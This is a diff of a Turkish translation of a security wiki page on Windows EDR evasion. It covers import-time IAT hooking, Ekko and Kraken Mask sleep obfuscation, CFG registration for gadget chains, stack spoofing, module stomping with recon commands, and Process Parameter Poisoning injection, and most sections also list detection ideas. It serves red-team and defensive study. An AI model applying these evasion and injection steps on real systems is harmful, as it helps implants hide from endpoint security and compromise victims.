-- Image-load evasion: LoadLibrary* hooking yapılıyorsa, memory masking olaylarıyla ilişkili şüpheli automation/clr assembly yüklemelerini izleyin.
+Algılama/DFIR değerlendirmeleri
+- IAT bütünlüğü: görüntü dışı (yığın/anonim) adreslere çözümlenen girdiler; içe aktarma işaretçilerinin düzenli olarak doğrulanması.
+- Yığın anomalileri: yüklenmiş görüntülere ait olmayan dönüş adresleri; görüntü dışı PIC'ye ani geçişler; tutarsız RtlUserThreadStart soy zinciri.
+- Yükleyici telemetrisi: IAT'ye işlem içinden yazmalar, içe aktarma thunk'larını değiştiren erken DllMain etkinliği, yükleme sırasında beklenmedik RX bölgelerinin oluşturulması.
+- Görüntü yükleme kaçınması: LoadLibrary* kancasını kullanıyorsanız, bellek maskeleme olaylarıyla ilişkili şüpheli otomasyon/clr derleme yüklemelerini izleyin.
 
 İlgili yapı taşları ve örnekler
-- Yükleme sırasında IAT patching yapan reflective loader’lar (örn. TitanLdr, AceLdr)
-- Memory masking hook’ları (örn. simplehook) ve stack-cutting PIC (stackcutting)
-- PIC call-stack spoofing stub’ları (örn. Draugr)
+- Yükleme sırasında IAT yamalaması yapan yansıtmalı yükleyiciler (örn. TitanLdr, AceLdr)
+- Bellek maskeleme kancaları (örn. simplehook) ve yığın kesen PIC (stackcutting)
+- PIC çağrı yığını sahteciliği saplamaları (örn. Draugr)
 
 
-## Import-Time IAT Hooking + Sleep Obfuscation (Crystal Palace/PICO)
+## <span class="translation-source-anchor" id="import-time-iat-hooking--sleep-obfuscation-crystal-palacepico"></span>İçe Aktarma Sırasında IAT Kancalama + Uyku Gizleme (Crystal Palace/PICO)
 
-### Resident PICO aracılığıyla import-time IAT hook’ları
+### <span class="translation-source-anchor" id="resident-pico-aracılığıyla-import-time-iat-hookları"></span><span class="translation-source-anchor" id="import-time-iat-hooks-via-a-resident-pico"></span>Yerleşik bir PICO üzerinden içe aktarma sırasında IAT kancaları
 
-Bir reflective loader’ı kontrol ediyorsanız, özel bir resolver ile loader’ın `GetProcAddress` pointer’ını değiştirerek `ProcessImports()` **sırasında** import’ları hook’layabilirsiniz:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
+Yansıtmalı bir yükleyiciyi denetliyorsanız, kancaları **sırasında** `ProcessImports()` içe aktarımlarına uygulayabilirsiniz. Bunun için yükleyicinin `GetProcAddress` işaretçisini, önce kancaları denetleyen özel bir çözümleyiciyle değiştirin:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
 
-- Geçici loader PIC kendini serbest bıraktıktan sonra da varlığını sürdüren bir **resident PICO** (persistent PIC object) oluşturun.
-- Loader’ın import resolver’ını üzerine yazan bir `setup_hooks()` işlevini export edin (örn. `funcs.GetProcAddress = _GetProcAddress`).
-- `_GetProcAddress` içinde ordinal import’ları atlayın ve `__resolve_hook(ror13hash(name))` gibi hash tabanlı bir hook araması kullanın. Hook varsa onu döndürün; yoksa gerçek `GetProcAddress`’e devredin.
-- Hook hedeflerini link time’da Crystal Palace `addhook "MODULE$Func" "hook"` girdileriyle kaydedin. Resident PICO içinde yer aldığı için hook geçerliliğini korur.
+- Geçici yükleyici PIC'si kendini serbest bıraktıktan sonra da varlığını sürdüren bir **yerleşik PICO** (kalıcı PIC nesnesi) oluşturun.
+- Yükleyicinin içe aktarma çözümleyicisinin üzerine yazan bir `setup_hooks()` işlevini dışa aktarın (örn. `funcs.GetProcAddress = _GetProcAddress`).
+- `_GetProcAddress` içinde sıra numaralı içe aktarmaları atlayın ve `__resolve_hook(ror13hash(name))` gibi karma tabanlı bir kanca araması kullanın. Bir kanca varsa onu döndürün; yoksa gerçek `GetProcAddress` işlevine devredin.
+- Kanca hedeflerini, Crystal Palace `addhook "MODULE$Func" "hook"` girdileriyle bağlantı zamanında kaydedin. Kanca, yerleşik PICO'nun içinde bulunduğundan geçerliliğini korur.
 
-Bu yöntem, yüklenen DLL’in code section’ını yükleme sonrası patch’lemeden **import-time IAT redirection** sağlar.
+Böylece yükleme sonrasında yüklenen DLL'nin kod bölümüne yama uygulamadan **içe aktarma sırasında IAT yönlendirmesi** yapılır.
 
-### Hedef PEB-walking kullanıyorsa hook’lanabilir import’ları zorlamak
+### <span class="translation-source-anchor" id="hedef-peb-walking-kullanıyorsa-hooklanabilir-importları-zorlamak"></span><span class="translation-source-anchor" id="forcing-hookable-imports-when-the-target-uses-peb-walking"></span>Hedef PEB taraması kullandığında kancalanabilir içe aktarmaları zorlamak
 
-Import-time hook’lar yalnızca işlev gerçekten hedefin IAT’sindeyse tetiklenir. Bir modül API’leri PEB-walk + hash ile çözümlüyorsa (import girdisi yoksa), loader’ın `ProcessImports()` yolunun bunları görmesi için gerçek bir import ekleyin:
+İçe aktarma sırasındaki kancalar yalnızca işlev hedefin IAT'sinde gerçekten bulunuyorsa devreye girer. Bir modül API'leri PEB taraması + karma yoluyla çözümlüyorsa (içe aktarma girdisi yoksa), yükleyicinin `ProcessImports()` yolu bu işlevi görecek şekilde gerçek bir içe aktarmayı zorlayın:
 
-- Hash’lenmiş export çözümlemesini (örn. `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) `&WaitForSingleObject` gibi doğrudan bir referansla değiştirin.
-- Derleyici bir IAT girdisi üretir; böylece reflective loader import’ları çözümlerken araya girilebilir.
+- Karmalanmış dışa aktarma çözümlemesini (örn. `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`), `&WaitForSingleObject` gibi doğrudan bir başvuruyla değiştirin.
+- Derleyici bir IAT girdisi oluşturur ve yansıtmalı yükleyici içe aktarımları çözümlerken araya girilmesini sağlar.
 
-### `Sleep()` patch’lemeden Ekko tarzı sleep/idle obfuscation
+### <span class="translation-source-anchor" id="sleep-patchlemeden-ekko-tarzı-sleepidle-obfuscation"></span><span class="translation-source-anchor" id="ekko-style-sleepidle-obfuscation-without-patching-sleep"></span>`Sleep()` üzerinde yama yapmadan Ekko tarzı uyku/boşta kalma gizleme
 
-`Sleep`’i patch’lemek yerine implantın kullandığı **gerçek wait/IPC primitive’lerini** (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`) hook’layın. Uzun beklemelerde, idle sırasında bellekteki image’i şifreleyen Ekko tarzı bir obfuscation chain içine çağrıyı sarın:<sup>[[31]](#references)[[27]](#references)</sup>
+`Sleep` üzerinde yama yapmak yerine, implantın kullandığı **gerçek bekleme/IPC temel öğelerini** yakalayın (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`). Uzun beklemelerde, boşta kalma sırasında bellekteki görüntüyü şifreleyen Ekko tarzı bir gizleme zinciriyle çağrıyı sarmalayın:<sup>[[31]](#references)[[27]](#references)</sup>
 
-- `NtContinue`’ı hazırlanmış `CONTEXT` frame’leriyle çağıran callback’lerden oluşan bir diziyi zamanlamak için `CreateTimerQueueTimer` kullanın.
-- Tipik chain (x64): image’i `PAGE_READWRITE` olarak ayarlayın → tam eşlenmiş image üzerinde `advapi32!SystemFunction032` aracılığıyla RC4 ile şifreleyin → blocking wait’i gerçekleştirin → RC4 ile şifreyi çözün → PE section’larını dolaşarak **section başına izinleri geri yükleyin** → tamamlandığını bildirin.
-- `RtlCaptureContext` bir template `CONTEXT` sağlar; bunu birden fazla frame’e kopyalayın ve her adımı çağırmak için register’ları (`Rip/Rcx/Rdx/R8/R9`) ayarlayın.
+- Tamamı hazırlanmış `CONTEXT` çerçeveleriyle `NtContinue` çağıran bir geri çağırım dizisi zamanlamak için `CreateTimerQueueTimer` kullanın.
+- Tipik zincir (x64): görüntüyü `PAGE_READWRITE` olarak ayarlayın → eşlenmiş görüntünün tamamında `advapi32!SystemFunction032` üzerinden RC4 ile şifreleyin → engelleyici beklemeyi gerçekleştirin → RC4 ile şifre çözün → PE bölümlerini dolaşarak **bölüm başına izinleri geri yükleyin** → tamamlandığını bildirin.
+- `RtlCaptureContext` bir şablon `CONTEXT` sağlar; bunu birden çok çerçeveye kopyalayın ve her adımı çağırmak için yazmaçları (`Rip/Rcx/Rdx/R8/R9`) ayarlayın.
 
-Operasyonel ayrıntı: Image maskelenmişken çağıranın devam etmesi için uzun beklemelerde (örn. `WAIT_OBJECT_0`) “success” döndürün. Bu yöntem, idle pencerelerinde modülü scanner’lardan gizler ve klasik “patched `Sleep()`” imzasından kaçınır.
+Operasyonel ayrıntı: uzun beklemelerde (ör. `WAIT_OBJECT_0`) “başarılı” döndürün; böylece görüntü maskelenmişken çağıran yürütmeye devam eder. Bu yöntem, boşta kalma aralıklarında modülü tarayıcılardan gizler ve klasik “yama uygulanmış `Sleep()`” imzasını önler.
 
-Tespit fikirleri (telemetry tabanlı)
-- `NtContinue`’a işaret eden `CreateTimerQueueTimer` callback patlamaları.
-- Büyük ve bitişik, image boyutundaki buffer’larda kullanılan `advapi32!SystemFunction032`.
-- Büyük aralığı kapsayan `VirtualProtect` çağrısının ardından özel section başına izin geri yüklemesi.
+Tespit fikirleri (telemetri tabanlı)
+- `CreateTimerQueueTimer` geri çağırımlarının `NtContinue`'e yöneldiği ani kümeler.
+- Büyük, bitişik ve görüntü boyutundaki arabelleklerde kullanılan `advapi32!SystemFunction032`.
+- Geniş bir aralıkta `VirtualProtect` kullanımı ve ardından özel bölüm başına izinlerin geri yüklenmesi.
 
-### Sleep-obfuscation gadget’ları için runtime CFG kaydı
+### <span class="translation-source-anchor" id="sleep-obfuscation-gadgetları-için-runtime-cfg-kaydı"></span><span class="translation-source-anchor" id="runtime-cfg-registration-for-sleep-obfuscation-gadgets"></span>Uyku gizleme araçları için çalışma zamanında CFG kaydı
 
-CFG etkin hedeflerde, `jmp [rbx]` veya `jmp rdi` gibi bir mid-function gadget’a yapılan ilk indirect jump, gadget modülün CFG metadata’sında bulunmadığı için genellikle sürecin `STATUS_STACK_BUFFER_OVERRUN` ile çökmesine yol açar. Ekko/Kraken tarzı chain’lerin hardened süreçlerde çalışmaya devam etmesi için:<sup>[[30]](#references)</sup>
+CFG etkin hedeflerde, `jmp [rbx]` veya `jmp rdi` gibi işlev ortasındaki bir araca yapılan ilk dolaylı sıçrama, araç modülün CFG meta verilerinde bulunmadığından genellikle işlemin `STATUS_STACK_BUFFER_OVERRUN` ile çökmesine yol açar. Ekko/Kraken tarzı zincirleri güçlendirilmiş işlemlerde çalışır durumda tutmak için:<sup>[[30]](#references)</sup>
 
-- Chain’in kullandığı her indirect destination’ı `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` ve `CFG_CALL_TARGET_VALID` girdileriyle kaydedin.
-- Yüklü image’lerdeki adresler için (`ntdll`, `kernel32`, `advapi32`), `MEMORY_RANGE_ENTRY` **image base** ile başlamalı ve **image boyutunun tamamını** kapsamalıdır.
-- Manually mapped/PIC/stomped bölgelerde bunun yerine **allocation base** ve allocation size kullanın.
-- Yalnızca dispatch gadget’ını değil, dolaylı olarak erişilen export’ları da (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, wait/event syscall’ları) ve indirect target olacak saldırgan denetimindeki executable section’ları da işaretleyin.
+- Zincirin kullandığı her dolaylı hedefi `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` ve `CFG_CALL_TARGET_VALID` girdileriyle kaydedin.
+- Yüklü görüntülerin (`ntdll`, `kernel32`, `advapi32`) içindeki adresler için `MEMORY_RANGE_ENTRY`, **görüntü tabanında** başlamalı ve **görüntünün tamamını** kapsamalıdır.
+- Elle eşlenmiş/PIC/stomp edilmiş bölgeler için bunun yerine **ayırma tabanını** ve ayırma boyutunu kullanın.
+- Yalnızca dağıtım aracını değil, dolaylı olarak ulaşılan dışa aktarımları da (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, bekleme/olay sistem çağrıları) ve dolaylı hedef hâline gelecek saldırgan denetimindeki tüm yürütülebilir bölümleri işaretleyin.
 
-Bu, ROP/JOP tarzı sleep chain’lerini “yalnızca CFG olmayan süreçlerde çalışır” durumundan `explorer.exe`, browser’lar, `svchost.exe` ve `/guard:cf` ile derlenmiş diğer endpoint’lerde yeniden kullanılabilir bir primitive’e dönüştürür.
+Bu, ROP/JOP tarzı uyku zincirlerini “yalnızca CFG olmayan işlemlerde çalışır” durumundan çıkarıp `explorer.exe`, tarayıcılar, `svchost.exe` ve `/guard:cf` ile derlenmiş diğer uç noktalar için yeniden kullanılabilir bir temel öğeye dönüştürür.
 
-### Uyuyan thread’ler için CET-safe stack spoofing
+### <span class="translation-source-anchor" id="uyuyan-threadler-için-cet-safe-stack-spoofing"></span><span class="translation-source-anchor" id="cet-safe-stack-spoofing-for-sleeping-threads"></span>Uyuyan iş parçacıkları için CET güvenli yığın sahteciliği
 
-`CONTEXT`’in tamamen değiştirilmesi gürültülüdür ve CET Shadow Stack sistemlerinde sorun çıkarabilir; çünkü spoof edilmiş `Rip`, hardware shadow stack ile uyumlu kalmalıdır. Daha güvenli bir sleep-masking yöntemi şöyledir:<sup>[[30]](#references)</sup>
+`CONTEXT`'in tamamen değiştirilmesi dikkat çeker ve CET Shadow Stack sistemlerinde sorunlara yol açabilir; çünkü sahte bir `Rip` yine de donanımsal gölge yığınla eşleşmelidir. Uyku sırasında daha güvenli bir maskeleme yöntemi şöyledir:<sup>[[30]](#references)</sup>
 
-- Aynı süreçteki başka bir thread’i seçin ve `NtQueryInformationThread` aracılığıyla `NT_TIB` / TEB stack sınırlarını (`StackBase`, `StackLimit`) okuyun.
-- Mevcut thread’in gerçek TEB/TIB’sini yedekleyin.
-- `GetThreadContext` ile gerçek uyku context’ini yakalayın.
-- Spoof context’ine **yalnızca** gerçek `Rip`’i kopyalayın; spoof edilmiş `Rsp`/stack state’i olduğu gibi bırakın.
-- Uyku penceresi boyunca, stack walker’ların geçerli bir stack aralığı içinde unwind etmesi için spoof thread’in `NT_TIB`’sini mevcut TEB’ye kopyalayın.
-- Wait tamamlandıktan sonra özgün TIB’yi ve thread context’ini geri yükleyin.
+- Aynı işlemdeki başka bir iş parçacığını seçin ve `NtQueryInformationThread` aracılığıyla onun `NT_TIB` / TEB yığın sınırlarını (`StackBase`, `StackLimit`) okuyun.
+- Geçerli iş parçacığının gerçek TEB/TIB'sini yedekleyin.
+- Gerçek uyku bağlamını `GetThreadContext` ile yakalayın.
+- Sahte bağlamın içine **yalnızca** gerçek `Rip` değerini kopyalayın; sahte `Rsp`/yığın durumunu olduğu gibi bırakın.
+- Uyku penceresi boyunca, yığın izleyicilerinin geçerli bir yığın aralığında çözümleme yapmasını sağlamak için sahte iş parçacığının `NT_TIB` yapısını geçerli TEB'ye kopyalayın.
+- Bekleme sona erdikten sonra özgün TIB'yi ve iş parçacığı bağlamını geri yükleyin.
 
-Bu yöntem, CET ile uyumlu bir instruction pointer’ı korurken TEB stack metadata’sına güvenerek unwind’leri doğrulayan EDR stack walker’larını yanıltır.
+Bu, TEB yığın meta verilerine güvenerek çözümlemeleri doğrulayan EDR yığın izleyicilerini yanıltırken CET ile tutarlı bir komut işaretçisini korur.
 
-### APC tabanlı alternatif: Kraken Mask
+### <span class="translation-source-anchor" id="apc-based-alternative-kraken-mask"></span>APC tabanlı alternatif: Kraken Mask
 
-Timer-queue dispatch fazla imza bırakıyorsa, aynı sleep-encrypt-spoof-restore dizisi, queued APC’ler kullanılarak suspend edilmiş bir helper thread’den çalıştırılabilir:<sup>[[27]](#references)</sup>
+Zamanlayıcı kuyruğu dağıtımı fazla belirgin bir imzaya sahipse, aynı uyku-şifreleme-sahteleme-geri yükleme dizisi, kuyruğa alınmış APC'ler kullanılarak askıya alınmış bir yardımcı iş parçacığından yürütülebilir:<sup>[[27]](#references)</sup>
 
-- Entry point olarak `NtTestAlert` kullanan bir helper thread oluşturun.
-- Hazırlanmış `CONTEXT` frame’lerini/APC’leri `NtQueueApcThread` ile sıraya alın ve `NtAlertResumeThread` ile çalıştırın.
-- Varsayılan 64 KB thread stack’ini tüketmemek için chain state’i helper stack’i yerine heap’te saklayın.
-- Start event’ini atomik olarak bildirmek ve beklemek için `NtSignalAndWaitForSingleObject` kullanın.
-- Scanner’ın yarısı geri yüklenmiş bir stack’i yakalayabileceği yarış penceresini azaltmak için TIB/context’i geri yüklemeden önce ana thread’i suspend edin (`NtSuspendThread` → restore → `NtResumeThread`).
+- Giriş noktası olarak `NtTestAlert` kullanarak bir yardımcı iş parçacığı oluşturun.
+- Hazırlanan `CONTEXT` çerçevelerini/APC'lerini `NtQueueApcThread` ile kuyruğa alın ve `NtAlertResumeThread` ile kuyruğu boşaltın.
+- Varsayılan 64 KB iş parçacığı yığınını tüketmemek için zincir durumunu yardımcı yığını yerine yığında saklayın.
+- Başlangıç olayını atomik olarak işaretleyip engellemek için `NtSignalAndWaitForSingleObject` kullanın.
+- Bir tarayıcının kısmen geri yüklenmiş bir yığını yakalayabileceği yarış penceresini daraltmak için TIB'yi/bağlamı geri yüklemeden önce ana iş parçacığını askıya alın (`NtSuspendThread` → geri yükleme → `NtResumeThread`).
 
-Bu yöntem, aynı RC4 masking ve stack-spoofing hedeflerini korurken `CreateTimerQueueTimer` + `NtContinue` imzasını helper-thread/APC imzasıyla değiştirir.
+Bu yöntem, aynı RC4 maskeleme ve yığın sahteleme hedeflerini korurken `CreateTimerQueueTimer` + `NtContinue` imzasını yardımcı iş parçacığı/APC imzasıyla değiştirir.
 
 Ek tespit fikirleri
-- Uyku, wait veya APC dispatch öncesinde `VmCfgCallTargetInformation` ile yapılan `NtSetInformationVirtualMemory` çağrıları.
-- `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` veya `ConnectNamedPipe` etrafında kullanılan `GetThreadContext`/`SetThreadContext`.
-- `NtQueryInformationThread` çağrısının ardından mevcut thread’in TEB/TIB stack sınırlarına doğrudan yazılması.
-- Dolaylı olarak `SystemFunction032`, `VirtualProtect` veya section-permission restoration helper’larına ulaşan `NtQueueApcThread`/`NtAlertResumeThread` chain’leri.
-- İmzalı modüller içindeki dispatch pivot’ları olarak `FF 23` (`jmp [rbx]`) veya `FF E7` (`jmp rdi`) gibi kısa gadget imzalarının tekrarlı kullanımı.
+- Uyku, bekleme veya APC dağıtımından kısa süre önce `NtSetInformationVirtualMemory` ile `VmCfgCallTargetInformation` kullanılması.
+- `GetThreadContext`/`SetThreadContext` çağrılarının `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` veya `ConnectNamedPipe` çevresinde kullanılması.
+- `NtQueryInformationThread` çağrısının ardından geçerli iş parçacığının TEB/TIB yığın sınırlarına doğrudan yazılması.
+- Dolaylı olarak `SystemFunction032`, `VirtualProtect` veya bölüm izinlerini geri yükleme yardımcılarına ulaşan `NtQueueApcThread`/`NtAlertResumeThread` zincirleri.
+- İmzalı modüller içinde dağıtım pivotları olarak `FF 23` (`jmp [rbx]`) veya `FF E7` (`jmp rdi`) gibi kısa gadget imzalarının tekrar tekrar kullanılması.
 
 
-## Precision Module Stomping
+## <span class="translation-source-anchor" id="precision-module-stomping"></span>Hassas Modül Ezme
 
-Module stomping, belirgin private executable memory ayırmak veya yeni bir sacrificial DLL yüklemek yerine payload’ları hedef süreçte zaten eşlenmiş bir DLL’in **`.text` section’ından** çalıştırır. Üzerine yazılacak hedef, payload’ı süreçte hâlâ ihtiyaç duyulan code path’leri bozmadan barındırabilecek **yüklü, disk-backed bir image** olmalıdır.<sup>[[1]](#references)[[2]](#references)</sup>
+Modül ezme, bariz özel yürütülebilir bellek ayırmak veya yeni bir gözden çıkarılabilir DLL yüklemek yerine, **hedef sürecin içinde önceden eşlenmiş bir DLL'nin `.text` bölümünden** yükleri yürütür. Üzerine yazılacak hedef, sürecin hâlâ ihtiyaç duyduğu kod yollarını bozmadan yükü barındırabilecek **yüklü, disk destekli bir imaj** olmalıdır.<sup>[[1]](#references)[[2]](#references)</sup>
 
-### Güvenilir hedef seçimi
+### <span class="translation-source-anchor" id="reliable-target-selection"></span>Güvenilir hedef seçimi
 
-`uxtheme.dll` veya `comctl32.dll` gibi yaygın modüllere gelişigüzel stomping yapmak kırılgandır: DLL uzak süreçte yüklü olmayabilir ve yeterince büyük olmayan bir code region sürecin çökmesine neden olur. Daha güvenilir bir iş akışı:
+`uxtheme.dll` veya `comctl32.dll` gibi yaygın modülleri gelişigüzel ezmek güvenilir değildir: DLL uzak süreçte yüklü olmayabilir ve kod bölgesi çok küçükse süreç çöker. Daha güvenilir bir iş akışı şöyledir:
 
-1. Hedef süreç modüllerini listeleyin ve yalnızca önceden yüklenmiş DLL’lerin adlarından oluşan bir include list tutun.
-2. Önce payload’ı oluşturun ve **tam byte size** değerini kaydedin.
-3. Aday DLL’leri disk üzerinde tarayın ve PE section **`.text` `Misc_VirtualSize`** değerini payload boyutuyla karşılaştırın. Bu değer, dosya boyutundan daha önemlidir; çünkü executable section’ın **belleğe eşlendiğindeki** boyutunu yansıtır.
-4. **Export Address Table (EAT)**’i ayrıştırın ve stomp başlangıç offset’i olarak export edilmiş bir işlevin RVA’sını seçin.
-5. **Blast radius**’u hesaplayın: payload seçilen işlev sınırını aşarsa, bellekte arkasından gelen bitişik export’ların üzerine yazar.
+1. Hedef işlemin modüllerini listeleyin ve hâlihazırda yüklenmiş DLL’lerden oluşan **yalnızca adları içeren bir dahil etme listesi** tutun.
+2. Önce yükü oluşturun ve **tam bayt boyutunu** kaydedin.
+3. Diskteki aday DLL’leri tarayın ve PE bölümündeki **`.text` `Misc_VirtualSize`** değerini yükün boyutuyla karşılaştırın. Bu değer dosya boyutundan daha önemlidir; çünkü yürütülebilir bölümün **belleğe eşlendiğindeki** boyutunu yansıtır.
+4. **Dışa Aktarım Adres Tablosunu (EAT)** ayrıştırın ve üzerine yazma işleminin başlangıç konumu olarak dışa aktarılan bir işlevin RVA değerini seçin.
+5. **Etki alanını** hesaplayın: yük seçilen işlevin sınırını aşarsa bellekte onun ardından yer alan bitişik dışa aktarımların üzerine yazılır.
 
-Gerçek ortamda görülen tipik recon/seçim yardımcıları:
+Sahada sıkça görülen keşif/seçim yardımcıları:
 
 ```cmd
 list-process-dlls.exe -p <PID> -n -o c:\payloads\modules.txt
@@ -1373,51 +1373,51 @@ python dump-exports.py -f <dll_path>
 python blast-radius.py -f <dll_path> -fnc <export_name> -s <payload_size>
 ```
 
-Operational notes
-- Tercihen, `LoadLibrary` / beklenmeyen image load'ların telemetry'sinden kaçınmak için remote process'te **zaten yüklü** DLL'leri kullanın.
-- Hedef uygulama tarafından nadiren çalıştırılan export'ları tercih edin; aksi takdirde normal code path'ler, thread oluşturulmadan önce veya sonra stomp edilmiş byte'lara erişebilir.
-- Büyük implant'lar, buffer'ın tamamının injector source içinde doğru şekilde temsil edilmesi için shellcode embedding'in string literal'dan **byte-array/braced initializer** biçimine değiştirilmesini gerektirebilir.
+Operasyonel notlar
+- `LoadLibrary`/beklenmeyen görüntü yüklemelerine ilişkin telemetriyi önlemek için uzak işlemde **zaten yüklenmiş** DLL’leri tercih edin.
+- Hedef uygulama tarafından nadiren çalıştırılan dışa aktarımları tercih edin; aksi hâlde normal kod yolları, iş parçacığı oluşturulmadan önce veya sonra üzerine yazılmış baytlara erişebilir.
+- Büyük implantlarda, tüm arabelleğin enjektör kaynak kodunda doğru biçimde temsil edilmesi için kabuk kodunun gömülme biçimini dize sabitinden **bayt dizisine/süslü parantezli başlatıcıya** dönüştürmek gerekir.
 
-Detection fikirleri
-- Daha yaygın olan private RWX/RX allocation'lar yerine **image-backed executable page'lere** (`MEM_IMAGE`, `PAGE_EXECUTE*`) yapılan remote write'lar.
-- Bellekteki byte'ları diskteki backing file ile artık eşleşmeyen export entry point'leri.
-- İlk byte'ları yakın zamanda değiştirilmiş meşru bir DLL export'u içinde çalışmaya başlayan remote thread'ler veya context pivot'ları.
-- DLL `.text` page'lerine yönelik, ardından thread oluşturulmasıyla sonuçlanan şüpheli `VirtualProtect(Ex)` / `WriteProcessMemory` dizileri.
+Tespit fikirleri
+- Daha yaygın özel RWX/RX ayırmaları yerine **görüntü destekli yürütülebilir sayfalara** yapılan uzak bellek yazmaları (`MEM_IMAGE`, `PAGE_EXECUTE*`).
+- Bellekteki baytları diskteki destek dosyasıyla artık eşleşmeyen dışa aktarım giriş noktaları.
+- İlk baytları kısa süre önce değiştirilmiş meşru bir DLL dışa aktarımının içinde yürütmeye başlayan uzak iş parçacıkları veya bağlam yönlendirmeleri.
+- DLL `.text` sayfalarına yönelik şüpheli `VirtualProtect(Ex)` / `WriteProcessMemory` çağrı dizileri ve ardından iş parçacığı oluşturulması.
 
-## Process Parameter Poisoning (P3)
+## <span class="translation-source-anchor" id="process-parameter-poisoning-p3"></span>İşlem Parametrelerini Zehirleme (P3)
 
-Process Parameter Poisoning (P3), klasik remote write yolunu (`VirtualAllocEx` + `WriteProcessMemory`) kullanmayan bir **process-injection / EDR-evasion** tekniğidir. Çalışan bir hedefe byte kopyalamak yerine, Windows'un seçili `CreateProcessW` başlangıç parametrelerini child process'e **kopyalayıp** `PEB->ProcessParameters` (`RTL_USER_PROCESS_PARAMETERS`) içinde saklamasından yararlanır.<sup>[[28]](#references)[[29]](#references)</sup>
+İşlem Parametrelerini Zehirleme (P3), klasik uzak yazma yolunu (`VirtualAllocEx` + `WriteProcessMemory`) kullanmayan bir **işlem enjeksiyonu / EDR atlatma** tekniğidir. Baytları hâlihazırda çalışan bir hedefe kopyalamak yerine, Windows’un **seçili `CreateProcessW` başlangıç parametrelerini alt işleme kopyalaması** ve bunları `PEB->ProcessParameters` içine kaydetmesi özelliğinden yararlanır. (`RTL_USER_PROCESS_PARAMETERS`).<sup>[[28]](#references)[[29]](#references)</sup>
 
-### `CreateProcessW` tarafından kopyalanan poisonable carrier'lar
+### <span class="translation-source-anchor" id="createprocessw-tarafından-kopyalanan-poisonable-carrierlar"></span><span class="translation-source-anchor" id="poisonable-carriers-copied-by-createprocessw"></span>`CreateProcessW` tarafından kopyalanan zehirlenebilir taşıyıcılar
 
-Kullanışlı carrier'lar şunlardır:
+Kullanışlı taşıyıcılar:
 
 - `lpCommandLine` → `RTL_USER_PROCESS_PARAMETERS.CommandLine`
 - `lpEnvironment` (`CREATE_UNICODE_ENVIRONMENT` ile) → `RTL_USER_PROCESS_PARAMETERS.Environment`
 - `STARTUPINFO.lpReserved` → `RTL_USER_PROCESS_PARAMETERS.ShellInfo`
 
-Pratik carrier kısıtlamaları:
+Taşıyıcılarla ilgili pratik kısıtlamalar:
 
-- `lpCommandLine`, `CreateProcessW` için **writable memory**'yi göstermeli ve null terminator dahil en fazla **32.767 Unicode karakter** olabilir.
-- `lpEnvironment`, art arda gelen `NAME=VALUE\0` string'lerinden oluşan ve fazladan bir `\0` ile sonlandırılan Unicode environment block olmalıdır.
-- `lpReserved` resmî olarak ayrılmıştır; bu nedenle `ShellInfo` eşlemesi, kararlı ve belgelenmiş bir contract yerine implementation detail olarak değerlendirilmelidir.
+- `CreateProcessW` için `lpCommandLine`, **yazılabilir belleği** işaret etmelidir; ayrıca sonlandırıcı null karakter dâhil en fazla **32.767 Unicode karakter** olabilir.
+- `lpEnvironment`, art arda gelen `NAME=VALUE\0` dizelerinden oluşan ve fazladan bir `\0` ile sonlandırılan bir Unicode ortam bloğu olmalıdır.
+- `lpReserved` resmî olarak ayrılmıştır; bu nedenle `ShellInfo` eşlemesi, belgelenmiş ve kararlı bir sözleşme yerine uygulama ayrıntısı olarak değerlendirilmelidir.
 
-Bu yöntem, normal process oluşturmayı **payload-transfer primitive**'ine dönüştürür. Operator, child process'i saldırganın kontrolündeki başlangıç verileriyle oluşturur ve cross-process kopyalamayı Windows'un yapmasını sağlar.
+Bu, normal süreç oluşturmayı **yük aktarımı ilkel işlemi** hâline getirir. Operatör, saldırganın denetimindeki başlangıç verileriyle alt süreci oluşturur ve süreçler arası kopyalamayı Windows’a yaptırır.
 
-### Remote write API'leri olmadan remote lookup akışı
+### <span class="translation-source-anchor" id="remote-write-apileri-olmadan-remote-lookup-akışı"></span><span class="translation-source-anchor" id="remote-lookup-flow-without-remote-write-apis"></span>Uzak yazma API’leri olmadan uzaktan arama akışı
 
-Child oluşturulduktan sonra, kopyalanan buffer'ı **read-only** primitive'lerle bulun:
+Alt süreç oluşturulduktan sonra, kopyalanan arabelleği **salt okunur** ilkellerle bulun:
 
 1. `NtQueryInformationProcess(ProcessBasicInformation)` → `PROCESS_BASIC_INFORMATION.PebBaseAddress` değerini alın
-2. Remote `PEB`'i okuyun
-3. `PEB.ProcessParameters` alanını izleyin
+2. Uzak `PEB`’yi okuyun
+3. `PEB.ProcessParameters` işaretçisini izleyin
 4. `RTL_USER_PROCESS_PARAMETERS` yapısını okuyun
-5. Seçilen pointer'ı kullanın:
+5. Seçilen işaretçiyi kullanın:
    - `parameters.CommandLine.Buffer`
    - `parameters.Environment`
    - `parameters.ShellInfo.Buffer`
 
-Minimal akış:
+En yalın akış:
 
 ```c
 NtQueryInformationProcess(hProcess, ProcessBasicInformation, &pbi, sizeof(pbi), &retLen);
@@ -1426,29 +1426,29 @@ NtReadVirtualMemoryEx(hProcess, peb.ProcessParameters, &params, sizeof(params), 
 // params.CommandLine.Buffer / params.Environment / params.ShellInfo.Buffer
 ```
 
-### Kopyalanan parametre arabelleğini yürütme
+### <span class="translation-source-anchor" id="executing-the-copied-parameter-buffer"></span>Kopyalanan parametre arabelleğini yürütme
 
-Kopyalanan parametre bölgesi genellikle `RW`’dir, yani yürütülebilir değildir. Yaygın bir P3 zinciri şöyledir:
+Kopyalanan parametre bölgesi genellikle yürütülebilir değil, `RW` durumundadır. Yaygın bir P3 zinciri şöyledir:
 
-1. İşlemi normal şekilde oluşturun (askıya alınmış olarak değil)
